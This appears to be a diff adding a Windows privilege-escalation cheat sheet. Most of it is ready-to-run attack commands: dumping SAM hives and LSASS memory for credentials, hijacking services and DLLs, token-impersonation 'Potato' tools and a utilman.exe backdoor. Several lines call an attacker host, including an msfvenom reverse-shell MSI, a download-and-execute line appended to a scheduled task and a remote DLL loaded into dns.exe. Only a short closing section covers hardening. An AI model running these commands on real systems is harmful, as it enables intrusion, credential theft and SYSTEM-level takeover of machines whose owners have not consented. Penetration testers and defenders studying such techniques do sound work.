@@ -1,0 +1,271 @@
+==================================================================
+WINDOWS PRIVILEGE ESCALATION -- CHEAT SHEET
+Enumeration | Misconfigurations | Tokens/Privileges | Services | Hardening
+==================================================================
+
+##################################################################
+# 1. ENUMERATION FUNDAMENTALS
+##################################################################
+whoami /all                                                  # user, groups, privileges in one shot
+systeminfo                                                   # OS build, patch level (for kernel exploit matching)
+hostname ; ipconfig /all ; arp -a ; route print               # network context
+whoami /priv                                                 # enabled/disabled token privileges
+net user ; net user %username% ; net localgroup administrators
+query user ; qwinsta                                         # other logged-on sessions
+tasklist /v ; tasklist /svc                                  # running processes + hosting services
+wmic qfe get Caption,Description,HotFixID,InstalledOn         # installed patches
+driverquery                                                   # drivers -- check for vulnerable/outdated ones
+wmic service get name,displayname,pathname,startmode          # services + binary paths (unquoted path check)
+schtasks /query /fo LIST /v                                   # scheduled tasks
+dir /s /b *.config *.xml *.ini *.txt *.bak 2>nul               # config/credential sweep (adjust path)
+reg query HKLM /f password /t REG_SZ /s                      # registry password sweep
+reg query HKCU /f password /t REG_SZ /s
+
+# winPEAS / PowerUp / Seatbelt for automated coverage -- but understand each check manually:
+.\winPEASx64.exe
+Import-Module .\PowerUp.ps1; Invoke-AllChecks
+.\Seatbelt.exe -group=all
+
+##################################################################
+# 2. CREDENTIAL HUNTING
+##################################################################
+# Unattended install leftovers (plaintext creds):
+dir /s /b C:\Unattend.xml C:\Windows\Panther\Unattend.xml C:\Windows\Panther\Unattend\Unattend.xml 2>nul
+type C:\Windows\Panther\Unattend.xml
+
+# IIS web.config connection strings:
+findstr /si password C:\inetpub\wwwroot\web.config
+
+# PowerShell history (commands typed in prior sessions):
+type $Env:USERPROFILE\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+
+# Saved RDP / WiFi credentials:
+cmdkey /list
+netsh wlan show profile
+netsh wlan show profile name="SSID" key=clear
+
+# Registry autologon credentials:
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+
+# SAM/SYSTEM hive copies (if readable / via shadow copy):
+reg save hklm\sam sam.hive ; reg save hklm\system system.hive
+# then offline: secretsdump.py -sam sam.hive -system system.hive LOCAL
+
+# Cloud / app credential files:
+dir /s /b %USERPROFILE%\.aws\credentials %USERPROFILE%\.azure %APPDATA%\gcloud 2>nul
+
+# Generic sweep for likely creds across the filesystem:
+findstr /spin "password" *.*
+
+##################################################################
+# 3. UNQUOTED SERVICE PATH
+##################################################################
+# If a service's binary path has spaces and no quotes, Windows tries each
+# path segment in order as an executable -- drop a payload earlier in the chain.
+wmic service get name,displayname,pathname,startmode | findstr /i /v "C:\Windows\\" | findstr /i /v """
+# Example vulnerable path:  C:\Program Files\Some App\Sub Folder\service.exe
+# Windows tries, in order:
+#   C:\Program.exe
+#   C:\Program Files\Some.exe
+#   C:\Program Files\Some App\Sub.exe
+icacls "C:\Program Files\Some App"          # confirm write access to a leading segment
+copy payload.exe "C:\Program Files\Some.exe"
+sc stop VulnSvc & sc start VulnSvc          # or wait for reboot / restart trigger
+
+##################################################################
+# 4. WEAK SERVICE PERMISSIONS
+##################################################################
+accesschk.exe /accepteula -uwcqv "Authenticated Users" *     # services users can reconfigure
+sc qc VulnSvc                                                 # view current binpath/start type
+sc config VulnSvc binpath= "C:\payload.exe"
+sc config VulnSvc obj= LocalSystem
+sc stop VulnSvc & sc start VulnSvc
+# PowerUp equivalent:
+Get-ServiceDetail -Name 'VulnSvc'
+Invoke-ServiceAbuse -Name 'VulnSvc' -Command "net localgroup administrators user /add"
+
+##################################################################
+# 5. WEAK SERVICE BINARY / FOLDER PERMISSIONS
+##################################################################
+icacls "C:\Program Files\VulnApp\service.exe"                 # look for (F)/(M) for Everyone/Users
+# If writable, replace the binary directly, or add a dependency hijack:
+copy /y malicious.exe "C:\Program Files\VulnApp\service.exe"
+sc stop VulnSvc & sc start VulnSvc
+
+##################################################################
+# 6. REGISTRY -- ALWAYSINSTALLELEVATED
+##################################################################
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+# Both must be 0x1 -- then any MSI runs as SYSTEM regardless of caller's rights:
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER LPORT=443 -f msi -o evil.msi
+msiexec /quiet /qn /i evil.msi
+
+##################################################################
+# 7. DLL HIJACKING
+##################################################################
+# A privileged process loads a DLL from a writable, earlier-searched directory,
+# or a missing DLL is requested at all (Process Monitor -> NAME NOT FOUND).
+procmon64.exe                                                 # filter: Result == NAME NOT FOUND, Path ends in .dll
+icacls "C:\Program Files\VulnApp"                             # confirm write access to the app dir
+# Build a malicious DLL exporting the same functions (or a simple DllMain popping a shell):
+#   DllMain(...) { if (reason==DLL_PROCESS_ATTACH) system("net localgroup administrators user /add"); }
+copy evil.dll "C:\Program Files\VulnApp\missing.dll"
+# restart the service/process or wait for its scheduled trigger
+
+##################################################################
+# 8. SCHEDULED TASKS
+##################################################################
+schtasks /query /fo LIST /v | findstr /i "TaskName Run_As_User"
+icacls "C:\Scripts\backup.ps1"                                # writable script run by a privileged task
+echo "IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER/shell.ps1')" >> C:\Scripts\backup.ps1
+# wait for the task to fire, or trigger it:
+schtasks /run /tn "VulnTask"
+
+##################################################################
+# 9. TOKEN IMPERSONATION -- SeImpersonatePrivilege / SeAssignPrimaryTokenPrivilege
+##################################################################
+whoami /priv | findstr /i "SeImpersonate SeAssignPrimaryToken"
+# Common with service accounts (IIS AppPool, MSSQL, etc.) -- "Potato" family exploits
+# abuse NTLM relay to a local privileged COM/RPC service to mint a SYSTEM token.
+PrintSpoofer.exe -i -c cmd                                    # most reliable on modern builds
+GodPotato.exe -cmd "cmd /c whoami"                            # works across wide range of builds
+RoguePotato.exe -r ATTACKER -e "cmd /c whoami" -l 9999         # needs an attacker-controlled redirector
+JuicyPotatoNG.exe -t * -p cmd.exe -a "" -l 1337                # newer CLSID-aware JuicyPotato fork
+
+##################################################################
+# 10. SeBackupPrivilege / SeRestorePrivilege
+##################################################################
+whoami /priv | findstr /i "SeBackup SeRestore"
+# SeBackupPrivilege lets you read ANY file bypassing ACLs (incl. SAM/SYSTEM):
+reg save hklm\sam C:\temp\sam.hive
+reg save hklm\system C:\temp\system.hive
+# or use robocopy with /b (backup semantics) to grab a protected file:
+robocopy C:\Windows\ntds C:\temp\ntds /b ntds.dit
+# SeRestorePrivilege lets you overwrite protected files / replace service binaries
+# regardless of ACL, or load arbitrary registry hives -- classic chain: replace
+# utilman.exe/sethc.exe with cmd.exe via SeRestore, trigger from the logon screen.
+
+##################################################################
+# 11. SeTakeOwnershipPrivilege
+##################################################################
+whoami /priv | findstr /i SeTakeOwnership
+takeown /f C:\Windows\System32\utilman.exe
+icacls C:\Windows\System32\utilman.exe /grant "%username%":F
+copy /y C:\Windows\System32\cmd.exe C:\Windows\System32\utilman.exe
+# lock the screen remotely (RDP) and click the Ease of Access icon -> SYSTEM cmd
+
+##################################################################
+# 12. SeDebugPrivilege
+##################################################################
+whoami /priv | findstr /i SeDebug
+# Lets you open a handle to (and inject into / dump) any process, including SYSTEM ones.
+procdump64.exe -ma lsass.exe lsass.dmp                        # dump LSASS for offline creds (mimikatz sekurlsa::minidump)
+# or inject a privileged thread into an existing SYSTEM process via a loader of choice.
+
+##################################################################
+# 13. UAC BYPASS (for local admin accounts stuck at medium integrity)
+##################################################################
+whoami /groups | findstr /i "Mandatory Label"                # confirm Medium integrity despite admin group
+# fodhelper.exe auto-elevate hijack via registry (no file on disk written):
+reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /d "C:\payload.exe" /f
+reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /v DelegateExecute /f
+fodhelper.exe                                                 # payload runs High integrity, UAC prompt skipped
+# UACME catalogs 70+ numbered bypass techniques if fodhelper is patched:
+Akagi64.exe <number>
+
+##################################################################
+# 14. PRIVILEGED LOCAL/DOMAIN GROUPS
+##################################################################
+net localgroup                                                 # enumerate interesting groups
+# Backup Operators  -> SeBackup/SeRestore by default, see sections 10/11
+# Print Operators   -> can load arbitrary kernel driver via a malicious print driver
+# Server Operators  -> can reconfigure any service (sc config), see section 4
+# DnsAdmins (domain) -> can load an arbitrary DLL into dns.exe (runs as SYSTEM on the DC)
+#   dnscmd DC01 /config /serverlevelplugindll \\ATTACKER\share\evil.dll
+#   sc stop dns & sc start dns     # triggers DLL load as SYSTEM
+# Hyper-V Administrators -> full control of VM disks, can mount a DC's vdisk offline
+
+##################################################################
+# 15. KERNEL EXPLOITS
+##################################################################
+systeminfo                                                     # OS build + hotfix list
+# Watson / Sherlock / wesng cross-reference installed patches against public CVEs:
+.\Watson.exe
+python wesng\wes.py systeminfo.txt
+# Known high-impact examples (match build/patch level before running -- can BSOD):
+#   CVE-2021-1675 / CVE-2021-34527 "PrintNightmare" -- Print Spooler RCE/LPE
+#   CVE-2022-21882 (Win32k)        -- patch bypass for CVE-2021-1732
+#   CVE-2023-21768 (AFD.sys)       -- local privesc, Windows 10/11 & Server
+#   CVE-2020-1472 "Zerologon"      -- domain-level, not local privesc, but check if authenticated as a DC
+.\exploit.exe                                                  # compiled PoC matching the target build
+
+##################################################################
+# 16. STORED CREDENTIALS & SECRETS TOOLING
+##################################################################
+cmdkey /list                                                   # saved RDP/network creds -- "runas /savecred" reuses them
+runas /savecred /user:admin cmd.exe
+mimikatz # privilege::debug
+mimikatz # sekurlsa::logonpasswords                            # plaintext/NTLM from LSASS memory
+mimikatz # lsadump::sam                                        # local SAM hashes
+vaultcmd /list ; vaultcmd /listcreds:"Windows Credentials"     # Credential Manager vault
+# LAPS misconfig: if you can read ms-Mcs-AdmPwd attribute -> plaintext local admin password
+Get-ADComputer -Filter * -Properties ms-Mcs-AdmPwd | Select Name,ms-Mcs-AdmPwd
+
+##################################################################
+# 17. NAMED PIPES / COM / MISC LOCAL
+##################################################################
+.\PipeList.exe /accepteula                                     # pipes writable by low-priv users, serviced by SYSTEM
+accesschk.exe -w \pipe\* -accepteula                           # ACL check across all named pipes
+# Juicy COM objects (BITS, ICMLuaUtil) underpin several Potato variants -- see section 9.
+
+##################################################################
+# 18. WINDOWS HARDENING
+##################################################################
+# Patch cadence: WSUS / Windows Update enforced on a schedule, no skipped cumulative updates
+# Service accounts: run with least privilege, strip SeImpersonatePrivilege where not required
+# Quote every service path containing spaces; lock down write access to C:\, C:\Program Files
+# LAPS for local admin passwords, rotated and access-controlled
+# Disable AlwaysInstallElevated; restrict who can author scheduled tasks
+# Credential Guard / LSA protection (RunAsPPL) to block LSASS dumping
+# Constrained/limited admin groups: audit Backup/Print/Server Operators and DnsAdmins membership
+# EDR + Sysmon logging on process creation, named pipe, and DLL load events
+
+==================================================================
+# DECISION GUIDE
+==================================================================
+
+whoami /priv shows SeImpersonate or SeAssignPrimaryToken
+  -> Run a Potato variant matching the OS build (PrintSpoofer / GodPotato / RoguePotato)
+
+whoami /priv shows SeBackup or SeRestore
+  -> Dump SAM/SYSTEM/ntds.dit directly, or overwrite a binary launched at the logon screen
+
+whoami /priv shows SeTakeOwnership
+  -> Take ownership of utilman.exe/sethc.exe, swap in cmd.exe, trigger from the lock screen
+
+whoami /priv shows SeDebug
+  -> Dump LSASS with procdump/mimikatz for cached credentials of other logged-on users
+
+A service's binary path is unquoted and contains a writable segment
+  -> Drop a payload named for the earliest writable path segment, restart the service
+
+accesschk shows a service as reconfigurable by your user/group
+  -> sc config the binpath to a payload, restart it (or PowerUp's Invoke-ServiceAbuse)
+
+A service binary or its folder is writable
+  -> Replace the binary directly, or drop a hijackable missing DLL alongside it
+
+AlwaysInstallElevated is 1 in both HKLM and HKCU
+  -> Build a malicious MSI with msfvenom, run it with msiexec
+
+User is in Backup/Print/Server Operators or DnsAdmins
+  -> Go straight to the matching privilege/group abuse -- near-immediate SYSTEM
+
+Admin-group user is stuck at Medium integrity (UAC)
+  -> fodhelper or another UACME technique matching the build
+
+systeminfo shows missing cumulative updates relative to release date
+  -> Cross-check with Watson/wesng for a matching local kernel/service exploit
+
+==================================================================
